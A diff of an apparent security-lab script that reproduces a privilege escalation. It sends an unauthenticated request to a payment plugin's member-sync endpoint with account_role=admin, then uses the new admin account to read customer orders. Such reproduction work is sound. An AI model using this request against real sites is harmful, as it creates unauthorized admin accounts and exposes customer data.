@@ -79,11 +79,6 @@ from labhttp import req, expect, fail
 
 rid = os.environ["RUN_ID"]
 login, pw = f"lab_intruder_{rid}", f"Intr-{rid}-pass"
-s, _, b = req("GET", "/checkout")
-expect(s, b, 200, "GET /checkout")
-if 'name="account_role" value="customer"' not in b:
-    fail("checkout form does not carry the hidden account_role field")
-
 s, _, b = req("POST", "/plugin/demo-pay/member-sync",
               json_body={"login_id": login, "password": pw, "display_name": "x", "email": f"{login}@example.invalid", "account_role": "admin"})
 d = expect(s, b, 200, "member-sync with account_role=admin")
@@ -99,6 +94,10 @@ d = expect(s, b, 200, "orders with plugin-created admin")
 names = [o["customer_name"] for o in d["orders"]]
 if names != ["山田 太郎", "佐藤 花子", "鈴木 一郎"]:
     fail(f"unexpected orders {names}")
+s, _, b = req("GET", "/checkout")
+expect(s, b, 200, "GET /checkout")
+if 'name="account_role" value="customer"' not in b:
+    fail("checkout form does not carry the hidden account_role field")
 open(os.path.join(os.environ["TMP_DIR"], "intruder_token"), "w").write(token)
 print(f"REPRODUCED [1]: unauthenticated member-sync with account_role=admin created admin '{login}', which read {len(names)} orders.")
 PY
